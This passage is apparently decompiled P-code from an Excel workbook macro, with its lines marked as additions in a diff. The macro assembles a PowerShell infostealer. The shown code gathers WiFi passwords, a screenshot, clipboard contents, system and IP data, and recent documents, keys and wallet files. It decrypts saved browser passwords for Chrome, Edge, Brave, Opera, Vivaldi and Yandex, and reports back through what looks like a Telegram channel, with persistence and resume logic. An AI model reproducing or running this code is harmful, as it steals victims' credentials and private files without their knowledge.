+PCODE:ThisWorkbook:532                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'?? *AUTO-RESUME ACTIVATED* ??\'+[char]10+\'?? User: \'+$env:USERNAME+[char]10+\'?? PC: \'+$env:COMPUTERNAME+[char]10+\'? Pending: \'+$pendingCount+\' items\'+[char]10+\'?? Progress: \'+$global:State.SentItems+\'/\'+$global:State.TotalItems)") & nl)
+PCODE:ThisWorkbook:533                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Resume all pending files") & nl)
+PCODE:ThisWorkbook:534                          , Decompiled      , sysObj27 = ((sysObj27 & "  $resumed=Resume-Pending") & nl)
+PCODE:ThisWorkbook:535                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($resumed -gt 0)") & Chr(123)) & "Send-TG (\'? Successfully resumed \'+$resumed+\' pending files!\')") & Chr(125)) & nl)
+PCODE:ThisWorkbook:536                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Check again for any remaining pending") & nl)
+PCODE:ThisWorkbook:537                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  $remainingPending=($global:SentLog.Keys|Where-Object") & Chr(123)) & "$global:SentLog[$_] -like \'PENDING*\'") & Chr(125)) & ").Count") & nl)
+PCODE:ThisWorkbook:538                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($remainingPending -gt 0)") & Chr(123)) & "Send-TG (\'?? Still pending: \'+$remainingPending+\' items (will retry)\')") & Chr(125)) & nl)
+PCODE:ThisWorkbook:539                          , Decompiled      , sysObj27 = ((((sysObj27 & Chr(125)) & "elseif($isResume)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:540                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'?? *RESUMING EXTRACTION* ??\'+[char]10+\'Phase: \'+$global:State.Phase+[char]10+\'Progress: \'+$global:State.SentItems+\'/\'+$global:State.TotalItems)") & nl)
+PCODE:ThisWorkbook:541                          , Decompiled      , sysObj27 = ((((sysObj27 & Chr(125)) & "elseif($hasCompleted)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:542                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Already completed - check for pending, scan for new files, then enter hibernation") & nl)
+PCODE:ThisWorkbook:543                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'?? *SYSTEM RESTARTED* ??\'+[char]10+\'?? PC: \'+$env:COMPUTERNAME+[char]10+\'? Previous extraction completed\'+[char]10+\'?? Checking for pending & new files...\')") & nl)
+PCODE:ThisWorkbook:544                          , Decompiled      , sysObj27 = ((sysObj27 & "  $resumed=Resume-Pending") & nl)
+PCODE:ThisWorkbook:545                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  if($resumed -gt 0)") & Chr(123)) & "Send-TG (\'? [RESTART] Resumed \'+$resumed+\' pending files!\')") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:546                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Quick scan for new files since last run") & nl)
+PCODE:ThisWorkbook:547                          , Decompiled      , sysObj27 = ((sysObj27 & "  $lastRun=[DateTime]::Parse($global:State.LastUpdate)") & nl)
+PCODE:ThisWorkbook:548                          , Decompiled      , sysObj27 = ((sysObj27 & "  $scanFolders=@([Environment]::GetFolderPath(\'Desktop\'),[Environment]::GetFolderPath(\'MyDocuments\'),$env:USERPROFILE+\'\\Downloads\')") & nl)
+PCODE:ThisWorkbook:549                          , Decompiled      , sysObj27 = ((sysObj27 & "  $scanExts=@(\'*.txt\',\'*.pdf\',\'*.doc\',\'*.docx\',\'*.xls\',\'*.xlsx\',\'*.zip\',\'*.key\',\'*.pem\',\'*.wallet\',\'*.kdbx\')") & nl)
+PCODE:ThisWorkbook:550                          , Decompiled      , sysObj27 = ((sysObj27 & "  $newFilesFound=0") & nl)
+PCODE:ThisWorkbook:551                          , Decompiled      , sysObj27 = ((sysObj27 & "  $tmpRestart=$env:TEMP+\'\\~rst\'+(Get-Random -Min 1000 -Max 9999)") & nl)
+PCODE:ThisWorkbook:552                          , Decompiled      , sysObj27 = ((sysObj27 & "  New-Item $tmpRestart -ItemType Directory -Force|Out-Null") & nl)
+PCODE:ThisWorkbook:553                          , Decompiled      , sysObj27 = (((sysObj27 & "  foreach($sf in $scanFolders)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:554                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(-not(Test-Path $sf))") & Chr(123)) & "continue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:555                          , Decompiled      , sysObj27 = (((sysObj27 & "    foreach($se in $scanExts)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:556                          , Decompiled      , sysObj27 = (((((sysObj27 & "      $files=Get-ChildItem $sf -Filter $se -ErrorAction SilentlyContinue|Where-Object") & Chr(123)) & "$_.Length-lt 10MB -and $_.LastWriteTime -gt $lastRun") & Chr(125)) & nl)
+PCODE:ThisWorkbook:557                          , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($nf in $files)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:558                          , Decompiled      , sysObj27 = ((sysObj27 & "        $fid=\'RESTART_\'+$nf.Name.Replace(\' \',\'_\')") & nl)
+PCODE:ThisWorkbook:559                          , Decompiled      , sysObj27 = (((sysObj27 & "        if(-not(Is-Sent $fid) -and (Is-NewOrModified $nf.FullName))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:560                          , Decompiled      , sysObj27 = ((sysObj27 & "          $destF=$tmpRestart+\'\\\'+$nf.Name") & nl)
+PCODE:ThisWorkbook:561                          , Decompiled      , sysObj27 = ((sysObj27 & "          Copy-Item $nf.FullName $destF -Force -EA 0") & nl)
+PCODE:ThisWorkbook:562                          , Decompiled      , sysObj27 = (((sysObj27 & "          if(Test-Path $destF)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:563                          , Decompiled      , sysObj27 = ((sysObj27 & "            $cap=\'[NEW FILE] \'+$nf.Name+\' (created since last run)\'") & nl)
+PCODE:ThisWorkbook:564                          , Decompiled      , sysObj27 = (((((sysObj27 & "            if(Send-File $destF $cap)") & Chr(123)) & "Mark-Sent $fid;$newFilesFound++;Save-Logs") & Chr(125)) & nl)
+PCODE:ThisWorkbook:565                          , Decompiled      , sysObj27 = (((sysObj27 & "          ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:566                          , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:567                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:568                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:569                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:570                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-Item $tmpRestart -Recurse -Force -EA 0") & nl)
+PCODE:ThisWorkbook:571                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($newFilesFound -gt 0)") & Chr(123)) & "Send-TG (\'?? [RESTART] Found and sent \'+$newFilesFound+\' new files!\')") & Chr(125)) & nl)
+PCODE:ThisWorkbook:572                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'?? Entering hibernation mode... (monitoring for new files)\')") & nl)
+PCODE:ThisWorkbook:573                          , Decompiled      , sysObj27 = ((sysObj27 & "  Start-Hibernation") & nl)
+PCODE:ThisWorkbook:574                          , Decompiled      , sysObj27 = ((sysObj27 & "  exit") & nl)
+PCODE:ThisWorkbook:575                          , Decompiled      , sysObj27 = ((((sysObj27 & Chr(125)) & "else") & Chr(123)) & nl)
+PCODE:ThisWorkbook:576                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'?? *SYSTEM RESTART DETECTED* ??\'+[char]10+\'User: \'+$env:USERNAME+[char]10+\'Checking for pending items...\')") & nl)
+PCODE:ThisWorkbook:577                          , Decompiled      , sysObj27 = ((sysObj27 & "  $resumed=Resume-Pending") & nl)
+PCODE:ThisWorkbook:578                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($resumed -gt 0)") & Chr(123)) & "Send-TG (\'? Resumed \'+$resumed+\' pending files!\')") & Chr(125)) & nl)
+PCODE:ThisWorkbook:579                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:581                          , Decompiled      , comment " Skip data collection if already completed"
+PCODE:ThisWorkbook:582                          , Decompiled      , sysObj27 = (((sysObj27 & "if($global:State.Phase -eq \'completed\')") & Chr(123)) & nl)
+PCODE:ThisWorkbook:583                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'? All data already collected. Entering hibernation mode...\')") & nl)
+PCODE:ThisWorkbook:584                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Jump to hibernation") & nl)
+PCODE:ThisWorkbook:585                          , Decompiled      , sysObj27 = ((sysObj27 & "  Start-Hibernation") & nl)
+PCODE:ThisWorkbook:586                          , Decompiled      , sysObj27 = ((sysObj27 & "  exit") & nl)
+PCODE:ThisWorkbook:587                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:589                          , Decompiled      , comment " Create temp folder"
+PCODE:ThisWorkbook:590                          , Decompiled      , sysObj27 = ((sysObj27 & "$tmp=$env:TEMP+\'\\~ex\'+(Get-Random -Min 10000 -Max 99999)") & nl)
+PCODE:ThisWorkbook:591                          , Decompiled      , sysObj27 = ((sysObj27 & "New-Item -Path $tmp -ItemType Directory -Force | Out-Null") & nl)
+PCODE:ThisWorkbook:592                          , Decompiled      , sysObj27 = (((sysObj27 & "Update-State \'collecting\' 5 100 $global:State.SentItems") & nl) & nl)
+PCODE:ThisWorkbook:594                          , Decompiled      , comment " ============ WiFi Passwords ============"
+PCODE:ThisWorkbook:595                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'WIFI\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:596                          , Decompiled      , sysObj27 = ((sysObj27 & "  $wifi=$tmp+\'\\wifi.txt\'") & nl)
+PCODE:ThisWorkbook:597                          , Decompiled      , sysObj27 = ((sysObj27 & "  $wifiData=\'\'") & nl)
+PCODE:ThisWorkbook:598                          , Decompiled      , sysObj27 = ((sysObj27 & "  $profiles=netsh wlan show profiles | Select-String -Pattern \':(.+)$\'") & nl)
+PCODE:ThisWorkbook:599                          , Decompiled      , sysObj27 = (((sysObj27 & "  foreach($p in $profiles)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:600                          , Decompiled      , sysObj27 = ((sysObj27 & "    $name=$p.Matches.Groups[1].Value.Trim()") & nl)
+PCODE:ThisWorkbook:601                          , Decompiled      , sysObj27 = ((sysObj27 & "    $detail=netsh wlan show profile name=$name key=clear") & nl)
+PCODE:ThisWorkbook:602                          , Decompiled      , sysObj27 = ((sysObj27 & "    $pass=$detail | Select-String -Pattern \'Key Content\\W+:(.+)$\'") & nl)
+PCODE:ThisWorkbook:603                          , Decompiled      , sysObj27 = ((((((((((((sysObj27 & "    if($pass)") & Chr(123)) & "$wifiData+=") & Chr(34)) & "SSID: $name - Pass: ") & Chr(34)) & "+$pass.Matches.Groups[1].Value.Trim()+") & Chr(34)) & "`r`n") & Chr(34)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:604                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:605                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($wifiData)") & Chr(123)) & "$wifiData | Out-File $wifi -Encoding UTF8; Send-Smart \'WIFI\' $wifi \'WiFi Passwords\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:606                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:608                          , Decompiled      , comment " ============ System Info ============"
+PCODE:ThisWorkbook:609                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'SYSINFO\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:610                          , Decompiled      , sysObj27 = ((sysObj27 & "  $sysinfo=$tmp+\'\\sysinfo.txt\'") & nl)
+PCODE:ThisWorkbook:611                          , Decompiled      , sysObj27 = ((sysObj27 & "  systeminfo | Out-File $sysinfo -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:612                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'SYSINFO\' $sysinfo \'System Info\'") & nl)
+PCODE:ThisWorkbook:613                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:615                          , Decompiled      , comment " ============ Screenshot ============"
+PCODE:ThisWorkbook:616                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'SCREENSHOT\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:617                          , Decompiled      , sysObj27 = ((sysObj27 & "  $screen=$tmp+\'\\screenshot.png\'") & nl)
+PCODE:ThisWorkbook:618                          , Decompiled      , sysObj27 = ((sysObj27 & "  Add-Type -AssemblyName System.Windows.Forms") & nl)
+PCODE:ThisWorkbook:619                          , Decompiled      , sysObj27 = ((sysObj27 & "  $bounds=[System.Windows.Forms.Screen]::PrimaryScreen.Bounds") & nl)
+PCODE:ThisWorkbook:620                          , Decompiled      , sysObj27 = ((sysObj27 & "  $bmp=New-Object System.Drawing.Bitmap($bounds.Width,$bounds.Height)") & nl)
+PCODE:ThisWorkbook:621                          , Decompiled      , sysObj27 = ((sysObj27 & "  $graphics=[System.Drawing.Graphics]::FromImage($bmp)") & nl)
+PCODE:ThisWorkbook:622                          , Decompiled      , sysObj27 = ((sysObj27 & "  $graphics.CopyFromScreen($bounds.Location,[System.Drawing.Point]::Empty,$bounds.Size)") & nl)
+PCODE:ThisWorkbook:623                          , Decompiled      , sysObj27 = ((sysObj27 & "  $bmp.Save($screen)") & nl)
+PCODE:ThisWorkbook:624                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'SCREENSHOT\' $screen \'Desktop Screenshot\'") & nl)
+PCODE:ThisWorkbook:625                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:627                          , Decompiled      , comment " ============ Clipboard ============"
+PCODE:ThisWorkbook:628                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'CLIPBOARD\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:629                          , Decompiled      , sysObj27 = ((sysObj27 & "  $clip=$tmp+\'\\clipboard.txt\'") & nl)
+PCODE:ThisWorkbook:630                          , Decompiled      , sysObj27 = ((sysObj27 & "  $clipData=Get-Clipboard -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:631                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($clipData)") & Chr(123)) & "$clipData | Out-File $clip -Encoding UTF8; Send-Smart \'CLIPBOARD\' $clip \'Clipboard Data\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:632                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:634                          , Decompiled      , comment " ============ IP & Location Info ============"
+PCODE:ThisWorkbook:635                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'IPINFO\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:636                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ipinfo=$tmp+\'\\ipinfo.txt\'") & nl)
+PCODE:ThisWorkbook:637                          , Decompiled      , sysObj27 = ((((((((sysObj27 & "  try") & Chr(123)) & "Invoke-RestMethod \'http://ip-api.com/json\' | Out-File $ipinfo -Encoding UTF8; Send-Smart \'IPINFO\' $ipinfo \'IP Location Info\'") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:638                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:640                          , Decompiled      , comment " ============ Installed Programs ============"
+PCODE:ThisWorkbook:641                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'PROGRAMS\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:642                          , Decompiled      , sysObj27 = ((sysObj27 & "  $progs=$tmp+\'\\programs.txt\'") & nl)
+PCODE:ThisWorkbook:643                          , Decompiled      , sysObj27 = ((sysObj27 & "  Get-ItemProperty HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName,DisplayVersion | Out-File $progs -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:644                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'PROGRAMS\' $progs \'Installed Programs\'") & nl)
+PCODE:ThisWorkbook:645                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:647                          , Decompiled      , comment " ============ Running Processes ============"
+PCODE:ThisWorkbook:648                          , Decompiled      , sysObj27 = (((sysObj27 & "if(-not(Is-Sent \'PROCESSES\'))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:649                          , Decompiled      , sysObj27 = ((sysObj27 & "  $procs=$tmp+\'\\processes.txt\'") & nl)
+PCODE:ThisWorkbook:650                          , Decompiled      , sysObj27 = ((sysObj27 & "  Get-Process | Select-Object Name,Id,Path | Out-File $procs -Encoding UTF8") & nl)
+PCODE:ThisWorkbook:651                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-Smart \'PROCESSES\' $procs \'Running Processes\'") & nl)
+PCODE:ThisWorkbook:652                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:654                          , Decompiled      , comment " Update state after basic info"
+PCODE:ThisWorkbook:655                          , Decompiled      , sysObj27 = (((sysObj27 & "Update-State \'browsers\' 20 100 $global:State.SentItems") & nl) & nl)
+PCODE:ThisWorkbook:657                          , Decompiled      , comment " ============ Browser Data Decryptor (All Windows) ============"
+PCODE:ThisWorkbook:658                          , Decompiled      , sysObj27 = ((sysObj27 & "Add-Type -AssemblyName System.Security") & nl)
+PCODE:ThisWorkbook:659                          , Decompiled      , sysObj27 = (((sysObj27 & "function Get-ChromeKey($lsPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:660                          , Decompiled      , sysObj27 = (((sysObj27 & "  try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:661                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(-not(Test-Path $lsPath))") & Chr(123)) & "return $null") & Chr(125)) & nl)
+PCODE:ThisWorkbook:662                          , Decompiled      , sysObj27 = ((sysObj27 & "    $js=Get-Content $lsPath -Raw|ConvertFrom-Json") & nl)
+PCODE:ThisWorkbook:663                          , Decompiled      , sysObj27 = ((sysObj27 & "    $encKey=[Convert]::FromBase64String($js.os_crypt.encrypted_key)") & nl)
+PCODE:ThisWorkbook:664                          , Decompiled      , sysObj27 = ((sysObj27 & "    $encKey=$encKey[5..($encKey.Length-1)]") & nl)
+PCODE:ThisWorkbook:665                          , Decompiled      , sysObj27 = ((sysObj27 & "    return [Security.Cryptography.ProtectedData]::Unprotect($encKey,$null,\'CurrentUser\')") & nl)
+PCODE:ThisWorkbook:666                          , Decompiled      , sysObj27 = (((((((sysObj27 & "  ") & Chr(125)) & "catch") & Chr(123)) & "return $null") & Chr(125)) & nl)
+PCODE:ThisWorkbook:667                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:669                          , Decompiled      , sysObj27 = (((sysObj27 & "function Decrypt-AES($enc,$key)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:670                          , Decompiled      , sysObj27 = (((sysObj27 & "  try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:671                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if($enc.Length -lt 15)") & Chr(123)) & "return \'\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:672                          , Decompiled      , sysObj27 = ((sysObj27 & "    $pre=[Text.Encoding]::ASCII.GetString($enc[0..2])") & nl)
+PCODE:ThisWorkbook:673                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($pre -eq \'v10\' -or $pre -eq \'v11\')") & Chr(123)) & nl)
+PCODE:ThisWorkbook:674                          , Decompiled      , sysObj27 = ((sysObj27 & "      $iv=$enc[3..14]") & nl)
+PCODE:ThisWorkbook:675                          , Decompiled      , sysObj27 = ((sysObj27 & "      $data=$enc[15..($enc.Length-17)]") & nl)
+PCODE:ThisWorkbook:676                          , Decompiled      , sysObj27 = ((sysObj27 & "      $aes=[Security.Cryptography.AesManaged]::new()") & nl)
+PCODE:ThisWorkbook:677                          , Decompiled      , sysObj27 = ((sysObj27 & "      $aes.Mode=\'GCM\'") & nl)
+PCODE:ThisWorkbook:678                          , Decompiled      , sysObj27 = ((sysObj27 & "      $aes.Key=$key;$aes.IV=$iv") & nl)
+PCODE:ThisWorkbook:679                          , Decompiled      , sysObj27 = ((sysObj27 & "      $dec=$aes.CreateDecryptor().TransformFinalBlock($data,0,$data.Length)") & nl)
+PCODE:ThisWorkbook:680                          , Decompiled      , sysObj27 = ((sysObj27 & "      return [Text.Encoding]::UTF8.GetString($dec)") & nl)
+PCODE:ThisWorkbook:681                          , Decompiled      , sysObj27 = (((((sysObj27 & "    ") & Chr(125)) & "else") & Chr(123)) & nl)
+PCODE:ThisWorkbook:682                          , Decompiled      , sysObj27 = ((sysObj27 & "      $dec=[Security.Cryptography.ProtectedData]::Unprotect($enc,$null,\'CurrentUser\')") & nl)
+PCODE:ThisWorkbook:683                          , Decompiled      , sysObj27 = ((sysObj27 & "      return [Text.Encoding]::UTF8.GetString($dec)") & nl)
+PCODE:ThisWorkbook:684                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:685                          , Decompiled      , sysObj27 = (((((sysObj27 & "  ") & Chr(125)) & "catch") & Chr(123)) & nl)
+PCODE:ThisWorkbook:686                          , Decompiled      , sysObj27 = (((sysObj27 & "    try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:687                          , Decompiled      , sysObj27 = ((sysObj27 & "      $dec=[Security.Cryptography.ProtectedData]::Unprotect($enc,$null,\'CurrentUser\')") & nl)
+PCODE:ThisWorkbook:688                          , Decompiled      , sysObj27 = ((sysObj27 & "      return [Text.Encoding]::UTF8.GetString($dec)") & nl)
+PCODE:ThisWorkbook:689                          , Decompiled      , sysObj27 = (((((((sysObj27 & "    ") & Chr(125)) & "catch") & Chr(123)) & "return \'\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:690                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:691                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:693                          , Decompiled      , sysObj27 = (((sysObj27 & "function Read-SQLite($dbPath,$query)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:694                          , Decompiled      , sysObj27 = ((sysObj27 & "  $results=@()") & nl)
+PCODE:ThisWorkbook:695                          , Decompiled      , sysObj27 = (((sysObj27 & "  try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:696                          , Decompiled      , sysObj27 = ((sysObj27 & "    $tempDb=$env:TEMP+\'\\sq_\'+[guid]::NewGuid().ToString()+\'.db\'") & nl)
+PCODE:ThisWorkbook:697                          , Decompiled      , sysObj27 = ((sysObj27 & "    Copy-Item $dbPath $tempDb -Force") & nl)
+PCODE:ThisWorkbook:698                          , Decompiled      , sysObj27 = ((sysObj27 & "    $bytes=[IO.File]::ReadAllBytes($tempDb)") & nl)
+PCODE:ThisWorkbook:699                          , Decompiled      , sysObj27 = ((sysObj27 & "    $str=[Text.Encoding]::Default.GetString($bytes)") & nl)
+PCODE:ThisWorkbook:700                          , Decompiled      , sysObj27 = ((sysObj27 & "    Remove-Item $tempDb -Force -EA 0") & nl)
+PCODE:ThisWorkbook:701                          , Decompiled      , sysObj27 = (((((sysObj27 & "    return @") & Chr(123)) & "Raw=$bytes;Str=$str") & Chr(125)) & nl)
+PCODE:ThisWorkbook:702                          , Decompiled      , sysObj27 = (((((((sysObj27 & "  ") & Chr(125)) & "catch") & Chr(123)) & "return $null") & Chr(125)) & nl)
+PCODE:ThisWorkbook:703                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:705                          , Decompiled      , sysObj27 = ((sysObj27 & "$browsers=@(") & nl)
+PCODE:ThisWorkbook:706                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Chrome\';Path=$env:LOCALAPPDATA+\'\\Google\\Chrome\\User Data\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:707                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Edge\';Path=$env:LOCALAPPDATA+\'\\Microsoft\\Edge\\User Data\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:708                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Brave\';Path=$env:LOCALAPPDATA+\'\\BraveSoftware\\Brave-Browser\\User Data\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:709                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Opera\';Path=$env:APPDATA+\'\\Opera Software\\Opera Stable\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:710                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'OperaGX\';Path=$env:APPDATA+\'\\Opera Software\\Opera GX Stable\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:711                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  @") & Chr(123)) & "Name=\'Vivaldi\';Path=$env:LOCALAPPDATA+\'\\Vivaldi\\User Data\'") & Chr(125)) & ",") & nl)
+PCODE:ThisWorkbook:712                          , Decompiled      , sysObj27 = (((((sysObj27 & "  @") & Chr(123)) & "Name=\'Yandex\';Path=$env:LOCALAPPDATA+\'\\Yandex\\YandexBrowser\\User Data\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:713                          , Decompiled      , sysObj27 = (((sysObj27 & ")") & nl) & nl)
+PCODE:ThisWorkbook:715                          , Decompiled      , sysObj27 = (((sysObj27 & "foreach($b in $browsers)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:716                          , Decompiled      , sysObj27 = ((sysObj27 & "  $bPath=$b.Path") & nl)
+PCODE:ThisWorkbook:717                          , Decompiled      , sysObj27 = ((sysObj27 & "  $defPath=$bPath+\'\\Default\'") & nl)
+PCODE:ThisWorkbook:718                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not(Test-Path $defPath))") & Chr(123)) & "continue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:719                          , Decompiled      , sysObj27 = ((sysObj27 & "  $bDir=$tmp+\'\\\'+$b.Name") & nl)
+PCODE:ThisWorkbook:720                          , Decompiled      , sysObj27 = ((sysObj27 & "  New-Item $bDir -ItemType Directory -Force|Out-Null") & nl)
+PCODE:ThisWorkbook:721                          , Decompiled      , sysObj27 = (((sysObj27 & "  $masterKey=Get-ChromeKey ($bPath+\'\\Local State\')") & nl) & nl)
+PCODE:ThisWorkbook:723                          , Decompiled      , comment " ===== PASSWORDS ====="
+PCODE:ThisWorkbook:724                          , Decompiled      , sysObj27 = ((sysObj27 & "  $loginDb=$defPath+\'\\Login Data\'") & nl)
+PCODE:ThisWorkbook:725                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $loginDb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:726                          , Decompiled      , sysObj27 = ((sysObj27 & "    $pwOut=$bDir+\'\\Passwords.txt\'") & nl)
+PCODE:ThisWorkbook:727                          , Decompiled      , sysObj27 = ((sysObj27 & "    $pwData=\'========== \'+$b.Name+\' PASSWORDS ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:728                          , Decompiled      , sysObj27 = ((sysObj27 & "    $raw=Read-SQLite $loginDb \'\'") & nl)
+PCODE:ThisWorkbook:729                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:730                          , Decompiled      , sysObj27 = ((sysObj27 & "      $urls=[regex]::Matches($raw.Str,\'(https?://[^\\x00-\\x1F\\x7F]+?)\\x00\')") & nl)
+PCODE:ThisWorkbook:731                          , Decompiled      , sysObj27 = ((sysObj27 & "      $count=0") & nl)
+PCODE:ThisWorkbook:732                          , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($u in $urls)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:733                          , Decompiled      , sysObj27 = ((sysObj27 & "        $url=$u.Groups[1].Value") & nl)
+PCODE:ThisWorkbook:734                          , Decompiled      , sysObj27 = (((sysObj27 & "        if($url -match \'^https?://\' -and $url.Length -gt 10 -and $url.Length -lt 500)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:735                          , Decompiled      , sysObj27 = ((sysObj27 & "          $pwData+=\'URL: \'+$url+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:736                          , Decompiled      , sysObj27 = ((sysObj27 & "          $pwData+=\'----------------------------------------\'+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:737                          , Decompiled      , sysObj27 = ((sysObj27 & "          $count++") & nl)
